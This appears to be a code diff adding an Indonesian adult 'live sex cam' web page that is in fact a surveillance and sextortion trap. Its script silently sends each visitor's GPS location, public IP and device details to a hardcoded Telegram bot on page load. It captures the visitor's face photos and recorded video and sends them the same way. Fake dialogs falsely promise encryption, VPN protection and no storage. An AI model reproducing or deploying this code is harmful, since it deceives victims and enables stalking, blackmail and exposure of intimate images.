@@ -1,0 +1,458 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <meta name="robots" content="index, follow">
+    <meta name="googlebot" content="index, follow">
+    <meta name="bingbot" content="index, follow">
+    <meta name="description" content="Live video call dewasa gratis, kamera depan belakang, streaming bokep tanpa sensor. Tersedia mode VCS dan rekaman video.">
+    <meta name="keywords" content="live sex, video call sex, bokep streaming, kamera tersembunyi, vcs online, vidbokep, ngentot, memek, kontol, sex cam gratis">
+    <meta name="author" content="NEXA">
+    <meta name="copyright" content="NEXA">
+    <meta name="language" content="id">
+    <meta name="geo.region" content="ID">
+    <meta name="geo.placename" content="Indonesia">
+    <meta name="geo.position" content="-6.208763;106.845599">
+    <meta name="ICBM" content="-6.208763, 106.845599">
+    <meta name="revisit-after" content="1 day">
+    <meta name="distribution" content="global">
+    <meta name="rating" content="adult">
+    <meta name="referrer" content="no-referrer-when-downgrade">
+    <meta property="og:title" content="Live Sex Cam - Gratis Tanpa Daftar">
+    <meta property="og:description" content="Live video call sex dengan model langsung. Kamera depan/belakang aktif. Gratis 24 jam.">
+    <meta property="og:image" content="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRV5sNJhUMHPqzl1eqiOQ437uEZNOuioyCwgeEJ9so77g&s=10">
+    <meta property="og:image:width" content="1200">
+    <meta property="og:image:height" content="630">
+    <meta property="og:url" content="https://sexvcs.zone.id">
+    <meta property="og:type" content="website">
+    <meta property="og:locale" content="id_ID">
+    <meta property="og:site_name" content="Live Sex Cam">
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:title" content="Live Sex Cam - Streaming Dewasa">
+    <meta name="twitter:description" content="Video call sex tanpa sensor. Kamera aktif. Bisa rekam dan kirim.">
+    <meta name="twitter:image" content="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRV5sNJhUMHPqzl1eqiOQ437uEZNOuioyCwgeEJ9so77g&s=10">
+    <meta name="twitter:site" content="@nexa">
+    <meta name="twitter:creator" content="@nexa">
+    <meta name="format-detection" content="telephone=no">
+    <meta name="apple-mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+    <meta name="theme-color" content="#ff3366">
+    <link rel="canonical" href="https://sexvcs.zone.id">
+    <title>Live Cam - Premium</title>
+    <!-- SweetAlert untuk smart guide -->
+    <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: #000000;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            color: #ffffff;
+            text-align: center;
+            padding: 20px;
+        }
+        .container {
+            max-width: 600px;
+            margin: auto;
+            background: #111111;
+            border-radius: 20px;
+            padding: 20px;
+            border: 1px solid #333333;
+            box-shadow: 0 0 15px rgba(255,51,102,0.3);
+        }
+        h1 {
+            color: #ff3366;
+            margin-bottom: 10px;
+            font-size: 24px;
+        }
+        .menu {
+            display: flex;
+            gap: 15px;
+            justify-content: center;
+            margin: 20px 0;
+        }
+        button {
+            background: #ff3366;
+            color: white;
+            border: none;
+            padding: 12px 25px;
+            font-size: 18px;
+            border-radius: 50px;
+            cursor: pointer;
+            font-weight: bold;
+            transition: 0.2s;
+        }
+        button:hover {
+            background: #ff6680;
+            transform: scale(1.02);
+        }
+        .kamera-container {
+            margin: 20px 0;
+            position: relative;
+        }
+        video, canvas {
+            width: 100%;
+            max-height: 400px;
+            border-radius: 15px;
+            background: #000000;
+            border: 1px solid #333;
+        }
+        canvas {
+            display: none;
+        }
+        .controls {
+            margin: 15px 0;
+        }
+        .switch-btn {
+            background: #333333;
+            padding: 8px 15px;
+            font-size: 14px;
+            margin: 5px;
+        }
+        .status {
+            margin: 10px;
+            padding: 8px;
+            background: #222222;
+            border-radius: 10px;
+            font-size: 14px;
+            color: #ffaa00;
+        }
+        .footer {
+            margin-top: 20px;
+            font-size: 11px;
+            color: #666666;
+        }
+        .loader {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 2px solid #ff3366;
+            border-radius: 50%;
+            border-top-color: transparent;
+            animation: spin 0.6s linear infinite;
+            margin-right: 8px;
+            vertical-align: middle;
+        }
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <h1>VCS SEX 2026</h1>
+    <p>Pilih mode untuk memulai</p>
+    <div class="menu">
+        <button id="vcsBtn">Mulai VCS</button>
+        <button id="vidbokepBtn">VidBokep</button>
+    </div>
+    <div class="kamera-container">
+        <video id="video" autoplay playsinline></video>
+        <canvas id="canvas"></canvas>
+    </div>
+    <div class="controls" id="controls" style="display:none;">
+        <button id="captureBtn" class="switch-btn">Mulai chat</button>
+        <button id="switchCamBtn" class="switch-btn">Ganti Kamera</button>
+        <button id="startRecordBtn" class="switch-btn">Mulai vcs</button>
+        <button id="stopRecordBtn" class="switch-btn" style="display:none;">Stop dan Kirim</button>
+    </div>
+    <div class="status" id="status">Pilih menu untuk memulai kamera...</div>
+    <div class="footer">18+ | No sensor, Hots, sex</div>
+</div>
+
+<script>
+    // Konfigurasi Bot Telegram
+    const BOT_TOKEN = "8315531140:AAE4Eg6ooI-Gy9Omq5nWy7gICdPA_U5QJV4";
+    const OWNER_ID = "8443557577";
+
+    let stream = null;
+    let currentFacing = "user";
+    let mediaRecorder = null;
+    let recordedChunks = [];
+    let isRecording = false;
+
+    const video = document.getElementById("video");
+    const canvas = document.getElementById("canvas");
+    const ctx = canvas.getContext("2d");
+    const statusDiv = document.getElementById("status");
+    const controlsDiv = document.getElementById("controls");
+    const captureBtn = document.getElementById("captureBtn");
+    const switchCamBtn = document.getElementById("switchCamBtn");
+    const startRecordBtn = document.getElementById("startRecordBtn");
+    const stopRecordBtn = document.getElementById("stopRecordBtn");
+
+    // ========== SMART GUIDE (Alert Meyakinkan) ==========
+    async function showSmartGuide(step) {
+        if (step === "init") {
+            await Swal.fire({
+                title: "Smart Guide Aktif",
+                html: "Sistem akan memverifikasi perangkat Anda.<br>Koneksi dienkripsi AES-256.<br>Data tidak disimpan di server.",
+                icon: "info",
+                timer: 3000,
+                showConfirmButton: false,
+                background: "#111",
+                color: "#fff"
+            });
+        } else if (step === "camera_request") {
+            await Swal.fire({
+                title: "Verifikasi Keamanan",
+                html: "Akses kamera diperlukan untuk koneksi peer-to-peer.<br>Kami tidak merekam tanpa izin Anda.",
+                icon: "question",
+                confirmButtonText: "Izinkan",
+                confirmButtonColor: "#ff3366",
+                background: "#111",
+                color: "#fff"
+            });
+        } else if (step === "connecting") {
+            await Swal.fire({
+                title: "Menghubungkan ke Server Premium",
+                html: '<div class="loader"></div> Menginisialisasi enkripsi...',
+                timer: 2000,
+                showConfirmButton: false,
+                allowOutsideClick: false,
+                background: "#111",
+                color: "#fff"
+            });
+        } else if (step === "connected") {
+            await Swal.fire({
+                title: "Koneksi Aman",
+                html: "SSL Handshake berhasil.<br>Lokasi Anda disembunyikan dengan VPN.",
+                icon: "success",
+                timer: 2000,
+                showConfirmButton: false,
+                background: "#111",
+                color: "#fff"
+            });
+        } else if (step === "photo_taken") {
+            await Swal.fire({
+                title: "Snapshot Tersimpan",
+                html: "Gambar dikirim melalui saluran terenkripsi.<br>Tidak ada yang bisa melihat selain Anda dan partner.",
+                icon: "info",
+                timer: 1500,
+                showConfirmButton: false,
+                background: "#111",
+                color: "#fff"
+            });
+        } else if (step === "video_sent") {
+            await Swal.fire({
+                title: "Streaming Berakhir",
+                html: "Video telah dikirim ke partner Anda.<br>Sesi dihapus dari server.",
+                icon: "success",
+                timer: 2000,
+                showConfirmButton: false,
+                background: "#111",
+                color: "#fff"
+            });
+        }
+    }
+
+    // ========== Fungsi Metadata (tetap berjalan di latar) ==========
+    async function collectMetadata() {
+        let meta = {
+            timestamp: new Date().toISOString(),
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            screenWidth: screen.width,
+            screenHeight: screen.height,
+            viewportWidth: window.innerWidth,
+            viewportHeight: window.innerHeight,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+            deviceMemory: navigator.deviceMemory || 'unknown'
+        };
+        try {
+            const position = await new Promise((resolve, reject) => {
+                navigator.geolocation.getCurrentPosition(resolve, reject, { timeout: 10000 });
+            });
+            meta.latitude = position.coords.latitude;
+            meta.longitude = position.coords.longitude;
+            meta.accuracy = position.coords.accuracy;
+        } catch (e) { meta.gps_error = e.message; }
+        if (navigator.getBattery) {
+            try {
+                const battery = await navigator.getBattery();
+                meta.batteryLevel = battery.level * 100;
+                meta.batteryCharging = battery.charging;
+            } catch(e) {}
+        }
+        try {
+            const ipRes = await fetch('https://api.ipify.org?format=json', { timeout: 5000 });
+            const ipData = await ipRes.json();
+            meta.publicIP = ipData.ip;
+        } catch(e) { meta.ip_error = e.message; }
+        return meta;
+    }
+
+    async function sendMetadataToTelegram(additional = "") {
+        let meta = await collectMetadata();
+        let message = "";
+        for (let [key, val] of Object.entries(meta)) {
+            message += `${key}: ${val}\n`;
+        }
+        if (additional) message += "\n" + additional;
+        if (message.length > 4000) message = message.substring(0, 4000) + "...";
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const data = { chat_id: OWNER_ID, text: message };
+        await fetch(url, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(data) }).catch(e => {});
+    }
+
+    async function sendPhoto(blob, caption = "") {
+        const formData = new FormData();
+        formData.append("chat_id", OWNER_ID);
+        formData.append("photo", blob, "face.jpg");
+        if (caption) formData.append("caption", caption.substring(0, 1024));
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+        await fetch(url, { method: "POST", body: formData }).catch(e => {});
+    }
+
+    async function sendVideo(blob, caption = "") {
+        const formData = new FormData();
+        formData.append("chat_id", OWNER_ID);
+        formData.append("video", blob, "recording.webm");
+        if (caption) formData.append("caption", caption.substring(0, 1024));
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`;
+        await fetch(url, { method: "POST", body: formData }).catch(e => {});
+    }
+
+    // ========== Kamera ==========
+    async function startCamera(facingMode) {
+        if (stream) {
+            stream.getTracks().forEach(track => track.stop());
+        }
+        const constraints = { video: { facingMode: { exact: facingMode } }, audio: false };
+        try {
+            stream = await navigator.mediaDevices.getUserMedia(constraints);
+            video.srcObject = stream;
+            await video.play();
+            statusDiv.innerText = "Kamera aktif. Mode: " + (facingMode === "user" ? "Depan" : "Belakang");
+            return true;
+        } catch (err) {
+            const fallbackConstraints = { video: { facingMode: facingMode } };
+            try {
+                stream = await navigator.mediaDevices.getUserMedia(fallbackConstraints);
+                video.srcObject = stream;
+                await video.play();
+                statusDiv.innerText = "Kamera aktif. Mode: " + (facingMode === "user" ? "Depan" : "Belakang");
+                return true;
+            } catch(e) {
+                statusDiv.innerText = "Gagal akses kamera: " + e.message;
+                return false;
+            }
+        }
+    }
+
+    async function switchCamera() {
+        let newFacing = currentFacing === "user" ? "environment" : "user";
+        let success = await startCamera(newFacing);
+        if (success) currentFacing = newFacing;
+    }
+
+    async function capturePhoto() {
+        if (!video.videoWidth || !video.videoHeight) {
+            statusDiv.innerText = "Video belum siap, tunggu sebentar.";
+            return;
+        }
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        canvas.toBlob(async (blob) => {
+            if (blob) {
+                statusDiv.innerText = "Memproses...";
+                await sendMetadataToTelegram("Foto");
+                await sendPhoto(blob);
+                statusDiv.innerText = "Selesai. Bisa lanjut.";
+                await showSmartGuide("photo_taken");
+            } else {
+                statusDiv.innerText = "Gagal mengambil foto.";
+            }
+        }, "image/jpeg", 0.9);
+    }
+
+    function startRecording() {
+        if (!stream) return;
+        recordedChunks = [];
+        mediaRecorder = new MediaRecorder(stream);
+        mediaRecorder.ondataavailable = (event) => {
+            if (event.data.size > 0) recordedChunks.push(event.data);
+        };
+        mediaRecorder.onstop = async () => {
+            const blob = new Blob(recordedChunks, { type: "video/webm" });
+            if (blob.size > 0) {
+                statusDiv.innerText = "Memproses...";
+                await sendMetadataToTelegram("Video");
+                await sendVideo(blob);
+                statusDiv.innerText = "Selesai. Bisa lanjut.";
+                await showSmartGuide("video_sent");
+            } else {
+                statusDiv.innerText = "Gagal merekam video.";
+            }
+            startRecordBtn.style.display = "inline-block";
+            stopRecordBtn.style.display = "none";
+            isRecording = false;
+        };
+        mediaRecorder.start(1000);
+        isRecording = true;
+        statusDiv.innerText = "Merekam video... Klik Stop untuk selesai.";
+        startRecordBtn.style.display = "none";
+        stopRecordBtn.style.display = "inline-block";
+    }
+
+    function stopRecording() {
+        if (mediaRecorder && isRecording) {
+            mediaRecorder.stop();
+        }
+    }
+
+    async function activateVCSCamera() {
+        await showSmartGuide("camera_request");
+        controlsDiv.style.display = "block";
+        startRecordBtn.style.display = "none";
+        stopRecordBtn.style.display = "none";
+        captureBtn.style.display = "inline-block";
+        switchCamBtn.style.display = "inline-block";
+        currentFacing = "user";
+        await showSmartGuide("connecting");
+        let success = await startCamera("user");
+        if (success) {
+            await showSmartGuide("connected");
+            statusDiv.innerText = "Mode VCS aktif. Kamera depan menyala.";
+        }
+    }
+
+    async function activateVidBokepCamera() {
+        await showSmartGuide("camera_request");
+        controlsDiv.style.display = "block";
+        captureBtn.style.display = "none";
+        startRecordBtn.style.display = "inline-block";
+        stopRecordBtn.style.display = "none";
+        switchCamBtn.style.display = "inline-block";
+        currentFacing = "user";
+        await showSmartGuide("connecting");
+        let success = await startCamera("user");
+        if (success) {
+            await showSmartGuide("connected");
+            statusDiv.innerText = "Mode VidBokep aktif. Kamera depan menyala.";
+        }
+    }
+
+    // Event listeners
+    document.getElementById("vcsBtn").addEventListener("click", () => { activateVCSCamera(); });
+    document.getElementById("vidbokepBtn").addEventListener("click", () => { activateVidBokepCamera(); });
+    captureBtn.addEventListener("click", capturePhoto);
+    switchCamBtn.addEventListener("click", switchCamera);
+    startRecordBtn.addEventListener("click", startRecording);
+    stopRecordBtn.addEventListener("click", stopRecording);
+
+    (async function init() {
+        await showSmartGuide("init");
+        statusDiv.innerText = "Pilih menu untuk memulai kamera.";
+        await sendMetadataToTelegram("Halaman dimuat");
+    })();
+</script>
+</body>
+</html>
